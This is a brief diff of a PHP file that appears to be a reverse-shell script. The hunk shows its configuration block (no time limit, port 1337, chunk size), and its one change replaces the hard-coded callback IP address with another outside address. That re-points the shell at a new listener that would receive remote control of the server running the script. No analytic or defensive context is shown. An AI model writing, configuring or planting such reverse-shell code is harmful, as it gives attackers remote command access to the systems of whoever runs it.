@@ -4,7 +4,7 @@
 
 set_time_limit (0);
 $VERSION = "1.0";
-$ip = '176.65.132.78';
+$ip = '89.149.237.55';
 $port = 1337;
 $chunk_size = 1400;
 $write_a = null;
